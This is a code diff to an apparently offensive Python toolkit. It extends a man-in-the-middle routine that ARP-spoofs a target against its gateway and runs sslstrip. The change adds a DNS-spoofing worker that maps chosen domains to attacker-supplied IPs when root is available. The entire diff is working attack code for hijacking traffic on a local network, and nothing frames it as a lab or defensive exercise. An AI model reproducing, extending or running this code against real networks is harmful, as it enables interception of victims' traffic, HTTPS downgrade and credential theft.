@@ -18,6 +18,7 @@ from ..config import PROJECT_ROOT, TMP_DIR
 
 BUNDLED_SPOOFER = PROJECT_ROOT / "redops" / "tools" / "bundled_arpspoof.py"
 BUNDLED_SSLSTRIP = PROJECT_ROOT / "redops" / "tools" / "sslstrip.py"
+BUNDLED_DNS_SPOOFER = PROJECT_ROOT / "redops" / "tools" / "bundled_dnsspoof.py"
 
 
 def _pick_engine():
@@ -41,7 +42,7 @@ def _iptables_redirect(app, port: int, on: bool):
 
 
 def run_mitm(app, target_ip: str, gateway_ip: str, iface: str,
-             sslstrip: bool = True, duration: int = 0):
+             sslstrip: bool = True, duration: int = 0, dns_rules=None):
     session = app.session
     session.section("ATTACK: HIJACK / MITM")
     session.kv("mitm_target", target_ip)
@@ -87,6 +88,25 @@ def run_mitm(app, target_ip: str, gateway_ip: str, iface: str,
         t = threading.Thread(target=_ssl_worker, daemon=True)
         t.start()
 
+    # optional DNS spoofing (bundled dnsspoof replacement; dsniff is gone
+    # from Termux repos). Needs root to bind UDP/53.
+    if dns_rules:
+        if BUNDLED_DNS_SPOOFER.exists() and app.caps.get("root"):
+            map_str = ",".join(f"{d}={ip}" for d, ip in dns_rules.items())
+
+            def _dns_worker():
+                runner.run_stream(
+                    [sys.executable or "python3", str(BUNDLED_DNS_SPOOFER),
+                     "--map", map_str],
+                    on_line=lambda ln: session.tool_line("[dnsspoof] " + ln),
+                )
+            threading.Thread(target=_dns_worker, daemon=True).start()
+            session.event(f"mitm: DNS spoof active for "
+                          f"{len(dns_rules)} domain rule(s)")
+        else:
+            session.event("mitm: DNS spoof needs root (bind UDP/53) - skipped",
+                          "WARN")
+
     timeout = duration if duration and duration > 0 else None
     label = f"{duration}s" if timeout else "until stopped"
     session.event(f"mitm: spoofing {target_ip} <-> {gateway_ip} for {label} ...")
@@ -98,6 +118,9 @@ def run_mitm(app, target_ip: str, gateway_ip: str, iface: str,
         )
     finally:
         ssl_proc_stop.set()
+        # stop the sslstrip/dnsspoof worker subprocesses too (they are
+        # registered with the runner; nothing else is live at this point)
+        runner.kill_active_processes(0.5)
         if redirect_added:
             _iptables_redirect(app, int(app.config.get("attack", "mitm_port", 8080)),
                                on=False)
